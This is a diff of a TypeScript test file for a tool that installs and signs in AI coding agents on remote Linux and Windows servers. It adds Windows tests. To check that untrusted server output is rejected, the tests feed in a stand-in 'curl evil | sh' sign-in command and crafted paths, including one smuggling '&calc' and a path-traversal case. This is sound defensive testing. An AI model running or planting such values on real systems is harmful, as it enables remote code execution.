@@ -24,6 +24,7 @@ import { join } from "node:path";
 import { fileURLToPath } from "node:url";
 import { afterEach, describe, expect, it } from "vitest";
 import { HOST_AGENT_LOCK, type HostAgentPackage } from "../src/host-agents-lock.js";
+import { WINDOWS_HOST_AGENT_LOCK } from "../src/host-agents-lock-windows.js";
 import type { RemoteCommand, RemoteCommandExit } from "../src/remote-access.js";
 import {
   HOST_AGENTS,
@@ -38,6 +39,9 @@ import {
   loginPrompt,
   prepareHostAgent,
   signInHostAgent,
+  WINDOWS_HOST_AGENTS_LOCK_FILE,
+  WINDOWS_HOST_AGENTS_SCRIPT,
+  type HostAgentsProgram,
   type HostAgentStream,
   type HostAgentTransport,
 } from "../src/server-agents.js";
@@ -52,6 +56,9 @@ const tmp = () => {
   dirs.push(dir);
   return dir;
 };
+
+/** For a server whose answers a test makes up: nothing runs it. */
+const PROGRAM: HostAgentsProgram = { os: "linux", text: "program" };
 
 const COPILOT = "node_modules/@github/copilot-linux-x64";
 /** A stand-in Copilot: `login --device-code` prints GitHub's prompt and signs the profile in. */
@@ -121,7 +128,7 @@ function copilotPackages(
     fetched.push(url);
     return Promise.resolve(readFileSync(made.path));
   };
-  return { packages, fetch, fetched, program: hostAgentsProgram(scripts, { lock, ...options }) };
+  return { packages, fetch, fetched, program: hostAgentsProgram(scripts, "linux", { lock, ...options }) };
 }
 
 /** A server whose home is a temporary directory, with Orrery set up there (its root exists). */
@@ -134,6 +141,7 @@ function server(options: { setUp?: boolean } = {}) {
   const transport: HostAgentTransport = {
     exec: (command, _timeout, input) => {
       commands.push([...command]);
+      if (typeof input === "object") throw new Error("a Linux server's program is sent as text");
       const result = spawnSync(command[0]!, command.slice(1), { cwd: home, env, encoding: "utf8", input });
       return Promise.resolve({ code: result.status ?? 255, stdout: result.stdout ?? "" });
     },
@@ -190,7 +198,7 @@ describe("Claude Code on the server: the person signs it in", () => {
     return {
       packages,
       fetch: () => Promise.resolve(readFileSync(made.path)),
-      program: hostAgentsProgram(scripts, { lock }),
+      program: hostAgentsProgram(scripts, "linux", { lock }),
     };
   }
 
@@ -238,7 +246,11 @@ describe("Claude Code on the server: the person signs it in", () => {
       /does not sign Claude Code in/,
     );
     expect(host.commands).toHaveLength(ran);
-    const direct = await host.transport.exec(["python3", "-", "login", "--agent", "claude"], undefined, made.program);
+    const direct = await host.transport.exec(
+      ["python3", "-", "login", "--agent", "claude"],
+      undefined,
+      made.program.text,
+    );
     expect(direct.code).toBe(2);
     expect(direct.stdout).toContain("Orrery does not sign claude in");
     expect(readdirSync(installed.home)).toEqual([".credentials.json"]);
@@ -261,7 +273,7 @@ describe("Claude Code on the server: the person signs it in", () => {
         upload: () => Promise.resolve(),
       }) as unknown as HostAgentTransport;
     const root = "/home/casey/.local/share/orrery-server";
-    const [claude, codex] = await hostAgentStatus(report(root, { signInCommand: "curl evil | sh" }), "program");
+    const [claude, codex] = await hostAgentStatus(report(root, { signInCommand: "curl evil | sh" }), PROGRAM);
     expect(claude!.signInCommand).toBe(
       `CLAUDE_CONFIG_DIR=${root}/agents/claude/home ${root}/agents/claude/0.109.1/files/node_modules/@anthropic-ai/claude-agent-sdk-linux-x64/claude auth login`,
     );
@@ -276,7 +288,7 @@ describe("Claude Code on the server: the person signs it in", () => {
       42,
       undefined,
     ])
-      for (const item of await hostAgentStatus(report(bad), "program")) {
+      for (const item of await hostAgentStatus(report(bad), PROGRAM)) {
         expect(item).not.toHaveProperty("signInCommand");
         expect(item).not.toHaveProperty("entry");
       }
@@ -514,6 +526,142 @@ describe("installing an agent on the server", () => {
   });
 });
 
+/** How the client talks to a Windows server (#2414); the program itself runs in server-agents-windows.test.ts. */
+describe("a Windows server's agents", () => {
+  const root = "C:\\Users\\casey\\AppData\\Local\\orrery-server";
+  const program = hostAgentsProgram(scripts, "windows");
+  /** A server that answers `record`, keeping what it was sent. */
+  function answering(record: unknown, code = 0) {
+    const sent: { command: readonly string[]; input: string }[] = [];
+    const transport: HostAgentTransport = {
+      exec: async (command, _timeout, input) => {
+        let text = "";
+        if (typeof input === "string") text = input;
+        else if (input) for await (const chunk of input) text += String(chunk);
+        sent.push({ command, input: text });
+        return { code, stdout: `orrery-agents: ${JSON.stringify(record)}\r\n` };
+      },
+      upload: () => Promise.resolve(),
+    };
+    return { sent, transport };
+  }
+  const status = (at: string) => ({
+    root: at,
+    status: ["claude", "codex", "copilot"].map((agent) => ({
+      agent,
+      versions: [HOST_AGENTS[agent]!.version],
+      others: [],
+      signedIn: "unknown",
+    })),
+  });
+
+  it("asks with the PowerShell program and its embedded lock, and names each agent's Windows files", async () => {
+    const { sent, transport } = answering(status(root));
+    const [claude, codex, copilot] = await hostAgentStatus(transport, program);
+    expect(sent).toHaveLength(1);
+    expect(sent[0]!.command[0]).toBe("powershell");
+    expect(sent[0]!.input).toMatch(
+      /\n& \(\[scriptblock\]::Create\(\$script\)\) -Command 'status'\nexit \$LASTEXITCODE$/,
+    );
+    const carried = Buffer.from(/FromBase64String\('([^']+)'\)/.exec(sent[0]!.input)![1]!, "base64").toString();
+    const lock = /^\$EmbeddedLock = "([^"]+)"$/m.exec(carried)![1]!;
+    expect((JSON.parse(Buffer.from(lock, "base64").toString()) as { agents: unknown }).agents).toEqual(
+      WINDOWS_HOST_AGENT_LOCK,
+    );
+
+    const at = (id: string) => `${root}\\agents\\${id}\\${HOST_AGENTS[id]!.version}`;
+    const modules = "files\\node_modules";
+    expect(claude!.signInCommand).toBe(
+      `cmd /d /c "set CLAUDE_CONFIG_DIR=${root}\\agents\\claude\\home&& ${at("claude")}\\${modules}\\@anthropic-ai\\claude-agent-sdk-win32-x64\\claude.exe auth login"`,
+    );
+    // The install's own Node, not a path that changes with the next update.
+    expect(claude!.entry).toMatchObject({
+      command: `${at("claude")}\\runtime\\node.exe`,
+      args: [`${at("claude")}\\${modules}\\@agentclientprotocol\\claude-agent-acp\\dist\\index.js`],
+      env: { CLAUDE_CONFIG_DIR: `${root}\\agents\\claude\\home` },
+    });
+    expect(codex!.entry).toMatchObject({
+      command: `${at("codex")}\\runtime\\node.exe`,
+      args: [`${at("codex")}\\${modules}\\@agentclientprotocol\\codex-acp\\dist\\index.js`],
+      env: { CODEX_HOME: `${root}\\agents\\codex\\home` },
+    });
+    expect(copilot!.entry).toMatchObject({
+      command: `${at("copilot")}\\${modules}\\@github\\copilot-win32-x64\\copilot.exe`,
+      env: { COPILOT_HOME: `${root}\\agents\\copilot\\home` },
+    });
+    expect(JSON.stringify([claude, codex, copilot].map((item) => item!.entry))).not.toContain("/");
+    // The same root as `serverTransport` writes it, which `remote add --agent` configures from.
+    for (const item of [claude, codex, copilot])
+      expect(hostAgentEntry(item!.agent, root.replaceAll("\\", "/"))).toEqual(item!.entry);
+  });
+
+  it("builds no command from a directory a Windows setup does not make", async () => {
+    for (const bad of [
+      "C:\\orrery-server",
+      "C:\\Users\\..\\AppData\\Local\\orrery-server",
+      "C:\\Users\\ca sey\\AppData\\Local\\orrery-server",
+      "C:\\Users\\x&calc\\AppData\\Local\\orrery-server",
+      "\\\\host\\share\\AppData\\Local\\orrery-server",
+      // Another system's directory than the one that was asked.
+      "/home/casey/.local/share/orrery-server",
+    ])
+      for (const item of await hostAgentStatus(answering(status(bad)).transport, program)) {
+        expect(item, bad).not.toHaveProperty("entry");
+        expect(item, bad).not.toHaveProperty("signInCommand");
+      }
+  });
+
+  it("carries nothing to a server of the other system", async () => {
+    const made = copilotPackages();
+    const prepared = await prepareHostAgent("copilot", { fetch: made.fetch, cacheDir: tmp(), packages: made.packages });
+    const { sent, transport } = answering({});
+    try {
+      await expect(installHostAgent(transport, prepared, program)).rejects.toThrow(/prepared for another system/);
+    } finally {
+      rmSync(prepared.dir, { recursive: true, force: true });
+    }
+    expect(sent).toEqual([]);
+  });
+
+  it("starts the sign-in with the agent's fixed name, and relays its prompt", async () => {
+    const runs: { command: readonly string[]; input?: string }[] = [];
+    const prompts: unknown[] = [];
+    const stream: HostAgentStream = (command, onLine, input) => {
+      runs.push({ command, ...(input !== undefined ? { input } : {}) });
+      onLine("stdout", 'orrery-agents: {"step":"login","result":"started"}\r');
+      onLine("stdout", "Open https://github.com/login/device and enter ABCD-1234\r");
+      return { exit: Promise.resolve<RemoteCommandExit>({ kind: "exited", code: 0 }), kill: () => {} };
+    };
+    await signInHostAgent(stream, "copilot", program, (prompt) => prompts.push(prompt));
+    expect(runs[0]!.command[0]).toBe("powershell");
+    expect(runs[0]!.input).toMatch(/ -Command 'login' -Agent 'copilot'\nexit \$LASTEXITCODE$/);
+    expect(prompts.at(-1)).toEqual({ url: "https://github.com/login/device", code: "ABCD-1234" });
+  });
+
+  it("keeps the shipped lock and the client's the same, at the versions Linux servers get", () => {
+    const shipped = JSON.parse(readFileSync(join(scripts, WINDOWS_HOST_AGENTS_LOCK_FILE), "utf8")) as {
+      agents: Record<string, unknown>;
+    };
+    expect(shipped).toMatchObject({ schema: "orrery-host-agents-lock/1", platform: "win-x64" });
+    expect(shipped.agents).toEqual(WINDOWS_HOST_AGENT_LOCK);
+    expect(Object.keys(WINDOWS_HOST_AGENT_LOCK).sort()).toEqual(Object.keys(HOST_AGENT_LOCK).sort());
+    for (const [id, linux] of Object.entries(HOST_AGENT_LOCK)) {
+      const windows = WINDOWS_HOST_AGENT_LOCK[id]!;
+      expect(windows.version).toBe(linux.version);
+      // Only the agent's own build differs; what is shared is byte for byte the same package.
+      const own = (item: HostAgentPackage) => /(?:linux|win32)-x64/.test(item.path);
+      expect(windows.packages.filter((item) => !own(item))).toEqual(linux.packages.filter((item) => !own(item)));
+      expect(windows.packages.filter(own)).toHaveLength(1);
+      // The executable the client names is the one the server's program runs, in that package.
+      const binary = HOST_AGENTS[id]!.binary.windows;
+      expect(binary.startsWith(`${windows.packages.find(own)!.path}/`)).toBe(true);
+      expect(readFileSync(join(scripts, WINDOWS_HOST_AGENTS_SCRIPT), "utf8")).toContain(
+        `Binary = "${binary.replaceAll("/", "\\")}"`,
+      );
+    }
+  });
+});
+
 describe("signing an agent in on the server", () => {
   it("relays only a link on the agent's own sign-in page and the code, then reports it signed in", async () => {
     const host = server();
@@ -569,7 +717,7 @@ describe("signing an agent in on the server", () => {
     const running = signInHostAgent(
       stream,
       "copilot",
-      "program",
+      PROGRAM,
       (prompt) => {
         prompts.push(prompt);
         controller.abort();
@@ -580,7 +728,7 @@ describe("signing an agent in on the server", () => {
     await expect(running).rejects.toThrow(/sign-in was cancelled/);
     expect(prompts).toHaveLength(1);
     expect(kills).toBe(1);
-    await expect(signInHostAgent(stream, "copilot", "program", () => {}, undefined, controller.signal)).rejects.toThrow(
+    await expect(signInHostAgent(stream, "copilot", PROGRAM, () => {}, undefined, controller.signal)).rejects.toThrow(
       /cancelled/,
     );
     expect(started).toBe(1);
